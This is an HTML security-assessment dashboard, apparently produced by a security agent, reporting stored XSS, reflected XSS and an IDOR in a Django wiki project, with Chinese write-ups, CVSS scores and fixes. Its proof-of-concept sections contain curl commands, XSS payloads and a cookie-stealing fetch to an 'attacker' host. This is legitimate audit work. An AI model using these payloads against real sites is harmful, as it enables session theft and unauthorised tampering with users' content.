@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SecAgent Vulnerability Dashboard</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background:#0f172a; color:#e2e8f0; padding:20px; }
+.dashboard { max-width:1200px; margin:0 auto; }
+h1 { font-size:24px; margin-bottom:8px; color:#f1f5f9; }
+.subtitle { color:#94a3b8; margin-bottom:24px; font-size:14px; }
+
+/* Stats row */
+.stats { display:flex; gap:16px; margin-bottom:24px; flex-wrap:wrap; }
+.stat-card { background:#1e293b; border-radius:8px; padding:16px 20px; flex:1; min-width:150px; }
+.stat-card .num { font-size:32px; font-weight:700; }
+.stat-card .label { color:#94a3b8; font-size:12px; text-transform:uppercase; margin-top:4px; }
+
+/* Charts */
+.charts { display:flex; gap:24px; margin-bottom:24px; flex-wrap:wrap; }
+.chart-box { background:#1e293b; border-radius:8px; padding:16px; flex:1; min-width:280px; }
+.chart-box h2 { font-size:14px; color:#94a3b8; margin-bottom:12px; text-transform:uppercase; }
+.bar-row { display:flex; align-items:center; margin-bottom:6px; }
+.bar-label { width:70px; font-size:12px; color:#94a3b8; text-align:right; padding-right:8px; }
+.bar { height:22px; border-radius:4px; display:flex; align-items:center; justify-content:flex-end; padding-right:8px; font-size:12px; font-weight:600; color:#fff; min-width:24px; transition:width 0.3s; }
+.status-item { margin-bottom:6px; font-size:14px; }
+
+/* Filters */
+.filters { margin-bottom:20px; display:flex; gap:8px; flex-wrap:wrap; }
+.filter-btn { background:#1e293b; border:1px solid #334155; color:#94a3b8; padding:6px 14px; border-radius:20px; cursor:pointer; font-size:13px; transition:all 0.2s; }
+.filter-btn:hover, .filter-btn.active { background:#3b82f6; color:#fff; border-color:#3b82f6; }
+
+/* Cards */
+.card { background:#1e293b; border-radius:8px; padding:20px; margin-bottom:16px; border-left:4px solid #334155; }
+.card[data-severity="critical"] { border-left-color:#dc2626; }
+.card[data-severity="high"] { border-left-color:#ea580c; }
+.card[data-severity="medium"] { border-left-color:#ca8a04; }
+.card[data-severity="low"] { border-left-color:#2563eb; }
+.card-header { display:flex; gap:8px; align-items:center; margin-bottom:8px; flex-wrap:wrap; }
+.fid { font-family:monospace; color:#64748b; font-size:13px; }
+.severity-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:700; color:#fff; text-transform:uppercase; }
+.status-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:600; color:#fff; }
+.category-tag { background:#334155; padding:2px 10px; border-radius:12px; font-size:11px; color:#94a3b8; }
+.card h3 { font-size:16px; margin-bottom:8px; color:#f1f5f9; }
+.summary { color:#cbd5e1; font-size:14px; line-height:1.5; margin-bottom:12px; }
+.detail { font-size:13px; color:#94a3b8; margin-bottom:8px; line-height:1.5; }
+.detail strong { color:#cbd5e1; }
+.detail pre { background:#0f172a; padding:10px; border-radius:6px; overflow-x:auto; margin-top:4px; font-size:12px; color:#e2e8f0; white-space:pre-wrap; word-break:break-all; }
+.remediation { border-top:1px solid #334155; padding-top:8px; margin-top:12px; }
+.screenshot { margin:12px 0; }
+.screenshot img { max-width:100%; border-radius:6px; border:1px solid #334155; }
+.screenshot p { font-size:12px; color:#64748b; margin-top:4px; text-align:center; }
+.missing { color:#ef4444; font-style:italic; padding:20px; text-align:center; background:#1e293b; border-radius:6px; }
+.cvss-block { background:#0f172a; padding:12px; border-radius:6px; margin:8px 0; }
+.cvss-block code { display:block; margin-bottom:8px; color:#60a5fa; font-size:12px; word-break:break-all; }
+.cvss-table { width:100%; border-collapse:collapse; font-size:12px; }
+.cvss-table td { padding:4px 8px; border-bottom:1px solid #1e293b; vertical-align:top; }
+.cvss-table td:first-child { width:30px; color:#60a5fa; font-family:monospace; white-space:nowrap; }
+.cvss-table td:last-child { color:#cbd5e1; }
+.hidden { display:none; }
+</style>
+</head>
+<body>
+<div class="dashboard">
+  <h1>🛡️ SecAgent Vulnerability Dashboard</h1>
+  <p class="subtitle">ylinux_old Security Assessment · 3 findings · 33% verified with PoC evidence</p>
+  
+  <div class="stats">
+    <div class="stat-card"><div class="num" style="color:#f1f5f9">3</div><div class="label">Total Findings</div></div>
+    <div class="stat-card"><div class="num" style="color:#16a34a">1</div><div class="label">Verified (PoC)</div></div>
+    <div class="stat-card"><div class="num" style="color:#ca8a04">2</div><div class="label">Partial</div></div>
+    <div class="stat-card"><div class="num" style="color:#dc2626">0</div><div class="label">Unverified</div></div>
+  </div>
+  
+  <div class="charts">
+    <div class="chart-box">
+      <h2>By Severity</h2>
+      <div class="bar-row"><span class="bar-label">CRITICAL</span><div class="bar" style="width:100%;background:#dc2626">1</div></div><div class="bar-row"><span class="bar-label">HIGH</span><div class="bar" style="width:100%;background:#ea580c">1</div></div><div class="bar-row"><span class="bar-label">MEDIUM</span><div class="bar" style="width:100%;background:#ca8a04">1</div></div><div class="bar-row"><span class="bar-label">LOW</span><div class="bar" style="width:0%;background:#2563eb">0</div></div><div class="bar-row"><span class="bar-label">INFO</span><div class="bar" style="width:0%;background:#6b7280">0</div></div>
+    </div>
+    <div class="chart-box">
+      <h2>Verification Status</h2>
+      <div class="status-item"><span style="color:#16a34a">●</span> ✅ Verified: 1 (33%)</div><div class="status-item"><span style="color:#ca8a04">●</span> ⚠️ Partial: 2 (67%)</div>
+    </div>
+  </div>
+  
+  <div class="filters">
+    <button class="filter-btn active" onclick="filterCards('all')">All (3)</button>
+    <button class="filter-btn" onclick="filterCards('critical')">Critical (1)</button>
+    <button class="filter-btn" onclick="filterCards('high')">High (1)</button>
+    <button class="filter-btn" onclick="filterCards('medium')">Medium (1)</button>
+    <button class="filter-btn" onclick="filterCards('verified')">✅ Verified</button>
+    <button class="filter-btn" onclick="filterCards('not_executed')">❌ Unverified</button>
+  </div>
+  
+  <div id="cards">
+    
+        <div class="card" data-severity="critical" data-category="xss" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-001</span>
+            <span class="severity-badge" style="background:#dc2626">CRITICAL (9.6)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>Wiki 帖子正文存储型 XSS：markup='none' 分支绕过 Markdown safe_mode，body_html 以 |safe 原样输出</h3>
+          <p class="summary">replyAJAX/replayAJAX、add_post、editPostAJAX 均在服务端以 markup='none' 保存用户正文，Post.save() 的 'none' 分支调用 Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(self.body))，既未传 safe_mode 也未做任何 HTML 清洗。ylinux_text_filter 只做 [A:ID]/[W:ID]/[I:ID] 的替换，不做转义。随后 body_html 在模板中以 {{ post.body_html|safe }} 输出（templates/wiki/post.html:12、editPostAJAX.html:19、replayAJAX.html:16、wiki/utils.py 的 POST_MAIN:18、wiki/topic.html:54/59），|safe 关闭了 Django 自动转义，导致用户提交的 HTML/JS 原样写入页面 -> 存储型 XSS。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 9.6/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何注册用户可在任意帖子中植入 JavaScript，脚本在所有浏览该帖子的用户（含管理员）浏览器中执行，从而窃取会话 Cookie（本项目的 SessionMiddleware 完全依赖 cookie 中的 session key）、以受害者身份发布/修改内容，形成蠕虫式传播。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：拥有一个已注册并激活的普通账号 <USER>/<PASSWORD>，并在任意可访问 Catalog 下存在一个 topic（ID=T）。
+
+1) 登录获取会话：
+```bash
+curl -i -c cookies.txt -X POST http://<HOST>:8001/account/ajax_login/ \
+  -d 'username=<USER>&password=<PASSWORD>'
+```
+2) 提交带 HTML 的回复（replayAJAX 走 POST 分支，markup 强制为 'none'）：
+```bash
+curl -b cookies.txt -X POST 'http://<HOST>:8001/wiki/replay/<T>/' \
+  --data-urlencode 'body=<img src=x onerror=alert(document.cookie)>'
+```
+（路由前缀见 app/wiki/urls.py 中 replayAJAX 的映射；若走 add_post：POST /wiki/add_post/<T>/ 提交 `body=<script>alert(1)</script>&markup=none`）
+3) 任意用户（含管理员）访问 `GET /wiki/topic/<T>/`，服务端从 ymedia 的 <T>.html 或 Post.body_html 读取内容并以 `|safe` 直接输出，页面渲染时 onerror 触发，弹出当前站点 cookie。
+
+预期效果：无需任何 HTML 净化，脚本在受害者浏览器执行；可用 payload 进一步为 `<img src=x onerror="fetch('//attacker/?'+document.cookie)">`。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review + 静态数据流核对（未提交表单，遵循只读约束）] 已逐行核实：app/wiki/views.py:432-436 将 request.POST['body'] 以 markup='none' 写入 Post；app/ydata/models.py:258-260 的 'none' 分支调用 Markdown(extensions=['fenced_code']).convert(ylinux_text_filter(...))，未传 safe_mode，而 lib/markdown/__init__.py:185-189 中 safe_mode 默认 False，raw HTML 会被保留（preprocessors.HtmlBlockPreprocessor）；app/ydata/models.py:396-452 的 ylinux_text_filter 只做附件/引用替换不做转义；最终 templates/wiki/topic.html:54/59、templates/wiki/post.html:12、templates/wiki/editPostAJAX.html:19、templates/wiki/replayAJAX.html:16、app/wiki/utils.py:18 均以 |safe 输出。动态 PoC 需登录并提交表单，超出允许的只读探测范围。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 统一对用户正文走 safe_mode='escape' 或使用 bleach/白名单 HTML 净化器，仅保留安全标签与属性；2) 取消 markup=='none' 分支中绕过 safe_mode 的写法（app/ydata/models.py:256 与 260 应保持一致）；3) 输出处对不可信 HTML 使用 django.utils.html.escape 之外的框架级安全标记（如 mark_safe 仅在净化后使用）；4) 模板中避免直接 |safe 渲染数据库字段。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="xss" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-002</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.0)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">xss</span>
+          </div>
+          <h3>密码重置视图反射型 XSS：key 路径参数未经转义拼接进 HttpResponseForbidden</h3>
+          <p class="summary">password_reset 视图在 activation_key 查不到 Register 记录时，直接将用户可控的 URL 路径参数 key 用 % 格式化拼进 HttpResponseForbidden 的 HTML 响应，未经任何转义，属于反射型 XSS。register 视图中存在完全相同的写法。路由正则 (?P<key>.+) 允许路径中出现标签字符，且该视图没有 login_required，未认证用户即可触发。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.0/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 反射型 XSS：任何未认证攻击者构造特制的重置密码链接（或 /account/register/<key>/ 链接）诱导他人点击，脚本在目标用户浏览器执行，可窃取会话、伪造操作。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：无。
+
+直接发送 GET 请求（payload 不含斜杠，因此不会与 `.+` 路径段冲突）：
+```bash
+curl -i 'http://<HOST>:8001/account/password/reset/%3Cscript%3Ealert(document.cookie)%3C%2Fscript%3E/'
+# 也可用未编码形式：
+curl -i 'http://<HOST>:8001/account/password/reset/<script>alert(1)</script>/'
+```
+预期（且已实际观察到）：HTTP 403，响应体为
+```html
+<h1>错误的 Key ： <script>alert(1)</script> </h1>
+```
+浏览器中即执行脚本。同样可利用 /account/register/<script>...</script>/。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（只读 GET，实际执行）] GET /account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/ 返回 HTTP 403，Content-Type: text/html; charset=utf-8，响应体为：<h1>错误的 Key ： <script>alert(1)</script> </h1> —— payload 未被 Django 自动转义，因为视图直接用 HttpResponseForbidden 返回字符串而不是模板渲染。</div>
+          <div class="screenshot"><img src="artifacts/F-002_password_reset_reflected_xss_http_probe.txt" alt="环境未提供浏览器截图工具，此处以 http_probe 原始响应文本作为佐证（内容见 observed / dynamic_evidence）" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: artifacts/F-002_password_reset_reflected_xss_http_probe.txt</p>'"><p>环境未提供浏览器截图工具，此处以 http_probe 原始响应文本作为佐证（内容见 observed / dynamic_evidence）</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 对拼接进 HttpResponse 的错误信息使用 django.utils.html.escape()，或改用模板渲染（自动转义）；2) 错误页面不回显不可信的 key；3) 两处均应改用 render_to_response 模板输出，禁止字符串拼接 HTML。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-003</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (8.5)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>editPostAJAX 缺失归属校验：任意登录用户可修改全站任意用户的帖子（IDOR）</h3>
+          <p class="summary">wiki 的 editPostAJAX 视图只用了 @login_required，拿到 postID 后直接 get_object_or_404(Post, pk=postID)，没有任何 post.user == request.user 的归属校验，也未检查 catalog.has_access，随后将 POST 的 body 写入并保存。因此任意登录用户可（a）GET 分支读取任意帖子对象；（b）POST 任意篡改他人帖子正文。同文件中 edit_topic（:217）和 manage_topic（:242）都有归属校验，此处明显遗漏。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 8.5/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意登录用户可修改全站任何用户的帖子内容（包括管理员发布的公告），可植入恶意内容/诱骗链接，破坏数据完整性并可结合存储型 XSS 进一步升级。</div>
+          <div class="detail"><strong>PoC:</strong><pre>前置条件：任意已注册并激活的普通账号 <USER>/<PASSWORD>；目标 Post 的 id（遍历 1..N 即可）。
+
+1) 登录：
+```bash
+curl -i -c cookies.txt -X POST http://<HOST>:8001/account/login/ajax/ \
+  -d 'username=<USER>&password=<PASSWORD>'
+```
+2) 查看他人帖子（GET 分支无归属校验）：
+```bash
+curl -b cookies.txt http://<HOST>:8001/wiki/post/1/editAJAX/
+```
+3) 直接篡改他人帖子正文：
+```bash
+curl -b cookies.txt -X POST http://<HOST>:8001/wiki/post/1/editAJAX/ \
+  --data-urlencode 'body=篡改后的内容'
+```
+预期效果：返回 200 并渲染 editPostAJAX.html，Post id=1 的 body/body_html 被替换，而 post.user 并非当前用户。
+（对比：同文件 edit_topic/manage_topic 均有 `if topic.user != request.user: return HttpResponseForbidden`，说明此处缺失归属校验是缺陷而非设计。）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（对照同文件内的归属校验实现）] 未执行动态写操作（环境禁止写请求）。静态核实：app/wiki/views.py:447-467 中 editPostAJAX 仅 @login_required + get_object_or_404(Post, pk=postID)，随后无条件 post.body = post_body; post.save()；而 app/wiki/views.py:217-218（edit_topic）与 :242-243（manage_topic）均有 if topic.user != request.user 拒绝分支，对比可证此处缺失归属检查。</div>
+          <div class="screenshot"><img src="artifacts/F-003_editPostAJAX_idor_code_review.txt" alt="环境未提供浏览器截图工具；以 app/wiki/views.py:447-467 代码审查记录作为佐证" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: artifacts/F-003_editPostAJAX_idor_code_review.txt</p>'"><p>环境未提供浏览器截图工具；以 app/wiki/views.py:447-467 代码审查记录作为佐证</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 editPostAJAX 中增加归属校验，例如：
+```python
+if post.user != request.user and not request.user.has_perm('ydata.edit_topic'):
+    return HttpResponseForbidden('<h1>您没有这个权限！</h1>')
+```
+并补充 catalog.has_access 检查；同时为所有写操作加上 CSRF 防护与仅 POST 修改。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
